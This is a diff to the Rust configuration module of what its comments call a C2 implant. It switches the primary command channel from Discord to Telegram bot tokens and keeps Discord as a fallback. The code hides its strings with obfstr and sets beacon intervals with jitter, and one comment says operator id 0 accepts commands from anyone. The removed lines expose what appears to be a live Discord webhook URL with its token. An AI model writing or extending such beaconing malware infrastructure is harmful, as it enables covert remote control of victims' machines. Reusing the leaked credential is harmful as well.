@@ -1,10 +1,18 @@
 use sha2::{Sha256, Digest};
 
 pub struct Config {
+    // Telegram C2 (primary)
+    pub telegram_bot_token: String,
+    pub telegram_chat_id: i64,
+    pub telegram_operator_id: i64,
+
+    // Discord C2 (legacy/fallback)
     pub discord_bot_token: String,
     pub discord_guild_id: u64,
     pub discord_channel_id: u64,
     pub discord_webhook: String,
+
+    // General
     pub encryption_key: [u8; 32],
     pub beacon_interval_ms: u64,
     pub jitter_percent: u8,
@@ -15,28 +23,53 @@ pub struct Config {
 
 impl Config {
     pub fn load() -> Self {
-        // Token priority: environment variable > hardcoded
-        // Set PC_TOKEN env var to override without recompiling
-        let token = std::env::var("PC_TOKEN").unwrap_or_else(|_| {
-            obfstr::obfstr!("YOUR_NEW_TOKEN_HERE").to_string()
+        // ═══════════════════════════════════════
+        // Telegram config (primary C2)
+        // Set these env vars on your test VM:
+        //   PC_TG_TOKEN=<your telegram bot token>
+        //   PC_TG_CHAT=<your chat id>
+        //   PC_TG_OPERATOR=<your telegram user id>
+        // ═══════════════════════════════════════
+        let tg_token = std::env::var("PC_TG_TOKEN").unwrap_or_else(|_| {
+            obfstr::obfstr!("YOUR_TELEGRAM_BOT_TOKEN_HERE").to_string()
         });
 
-        let webhook = std::env::var("PC_WEBHOOK").unwrap_or_else(|_| {
-            obfstr::obfstr!(
-                "https://discord.com/api/webhooks/1520918673676697650/5bs7UCeyufQZmlF8RZTLONBBUm26CHUIk6B0tNSbcun_lTIkY36XiksR-DmBYnbWK7T5"
-            ).to_string()
-        });
-
-        let channel_id: u64 = std::env::var("PC_CHANNEL")
+        let tg_chat: i64 = std::env::var("PC_TG_CHAT")
             .ok()
             .and_then(|s| s.parse().ok())
-            .unwrap_or(1520914737305751806);
+            .unwrap_or(0);
+
+        let tg_operator: i64 = std::env::var("PC_TG_OPERATOR")
+            .ok()
+            .and_then(|s| s.parse().ok())
+            .unwrap_or(0); // 0 = accept commands from anyone in the chat
+
+        // ═══════════════════════════════════════
+        // Discord config (legacy fallback)
+        // ═══════════════════════════════════════
+        let discord_token = std::env::var("PC_TOKEN").unwrap_or_else(|_| {
+            obfstr::obfstr!("YOUR_DISCORD_TOKEN_HERE").to_string()
+        });
+
+        let discord_webhook = std::env::var("PC_WEBHOOK").unwrap_or_else(|_| {
+            obfstr::obfstr!("YOUR_DISCORD_WEBHOOK_HERE").to_string()
+        });
+
+        let discord_channel: u64 = std::env::var("PC_CHANNEL")
+            .ok()
+            .and_then(|s| s.parse().ok())
+            .unwrap_or(0);
 
         Config {
-            discord_bot_token: token,
-            discord_guild_id: 1520914737305751803,
-            discord_channel_id: channel_id,
-            discord_webhook: webhook,
+            telegram_bot_token: tg_token,
+            telegram_chat_id: tg_chat,
+            telegram_operator_id: tg_operator,
+
+            discord_bot_token: discord_token,
+            discord_guild_id: 0,
+            discord_channel_id: discord_channel,
+            discord_webhook: discord_webhook,
+
             encryption_key: Self::derive_key(),
             beacon_interval_ms: 15_000,
             jitter_percent: 30,
